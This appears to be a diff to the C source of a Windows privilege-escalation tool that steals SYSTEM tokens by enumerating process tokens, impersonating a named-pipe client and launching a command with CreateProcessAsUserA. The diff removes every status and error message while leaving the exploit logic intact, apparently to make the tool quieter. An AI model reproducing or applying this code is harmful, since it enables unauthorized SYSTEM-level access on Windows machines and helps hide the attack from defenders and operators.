@@ -62,16 +62,12 @@ void execute_process_with_primary_token(char *command, BOOL console_mode)
 	TOKEN_PRIVS token_privs;
 
 	// Enumerate tokens
-	output_status_string("[*] Enumerating tokens...");
 
 	token_list = get_token_list(&num_tokens, &token_privs);
 	if (!token_list)
 	{
-		output_status_string("[-] Failed to enumerate tokens with error code: %d\n", GetLastError());
 		return;
 	}
-	output_status_string("Done!\n");
-	output_status_string("[*] Processing tokens, looking for NT AUTHORITY\\DECODER... just kidding ;-) looking for:NT AUTHORITY\\SYSTEM...\n");
 	// Process all tokens to get determinue unique names and delegation abilities
 	for (i=0;i<num_tokens;i++)
 	if (token_list[i].token)
@@ -82,7 +78,6 @@ void execute_process_with_primary_token(char *command, BOOL console_mode)
 			if (!assignprimarypriv_gained && has_assignprimarytoken_priv(token_list[i].token)){
 				if (TryEnableAssignPrimaryPriv(token_list[i].token) == 0)
 				{
-					output_status_string("[+] Requested token found!!!\n");
 					assignprimarypriv_gained = TRUE;
 					ImpersonateLoggedOnUser(token_list[i].token);
 					create_process(token_list[i].token, command, console_mode, SecurityImpersonation);
@@ -93,7 +88,6 @@ void execute_process_with_primary_token(char *command, BOOL console_mode)
 		//process_user_token(token_list[i].token, uniq_tokens, &num_unique_tokens, BY_USER);
 		//process_user_token(token_list[i].token, uniq_tokens, &num_unique_tokens, BY_GROUP);
 	}
-	output_status_string("[-] Requested token not found :-(\n");
 	
 	
 cleanup:
@@ -152,14 +146,12 @@ void create_process(HANDLE token, char *command, BOOL console_mode, SECURITY_IMP
 
 	if (console_mode) //console_mode
 	{
-		output_status_string("[*] Attempting to create new child process and communicate via anonymous pipe\n\n");
 		CreateProcessWithPipeComm(primary_token, command);
-		output_status_string("[*] Returning from exited process\n");
 		return;
 	}
 	else
 	{
-		if (CreateProcessAsUserA(
+		CreateProcessAsUserA(
       		primary_token,            // client's access token
       		NULL,              // file to execute
       		command,     // command line
@@ -171,10 +163,7 @@ void create_process(HANDLE token, char *command, BOOL console_mode, SECURITY_IMP
      		NULL,              // name of current directory
       		&si,               // pointer to STARTUPINFO structure
       		&pi                // receives information about new process
-   		))
-			output_status_string("[+] Created new process with token successfully\n");
-		else 
-			output_status_string("[-] Failed to create new process: %d\n", GetLastError());
+   		);
 	}
 
 	CloseHandle(primary_token);
@@ -222,18 +211,14 @@ int PipeServer(wchar_t * PipeName)
 	if (hPipe == INVALID_HANDLE_VALUE) {
 
 	
-		printf("Error CreatePipe %d", GetLastError());
 		return 0;
 	}
 
-	printf("[*] Listening on pipe %S, waiting for client to connect\n", server);
 	isConnected = ConnectNamedPipe(hPipe, NULL) ? TRUE : (GetLastError() == ERROR_PIPE_CONNECTED);
 	if (isConnected)
 	{
-		printf("[*] Client connected!\n");
 		ReadFile(hPipe, buffer, sizeof(buffer) - 1, &dwRead, NULL);
 		if (!ImpersonateNamedPipeClient(hPipe)) {
-			printf("[-] Failed to impersonate the client.%d %d\n", GetLastError(), dwRead);
 			return 0;
 		}
 		
@@ -285,7 +270,6 @@ void CreatePipeServer(wchar_t* pipename)
 	HANDLE hThread1 = NULL;
 	
 	DWORD dwThreadId1 = 0;
-    printf("[*] Creating Pipe: %S\n", pipename);
 	hThread1 = CreateThread(NULL, 0, PipeClient, pipename, 0, &dwThreadId1);
 	PipeServer(pipename);
 }
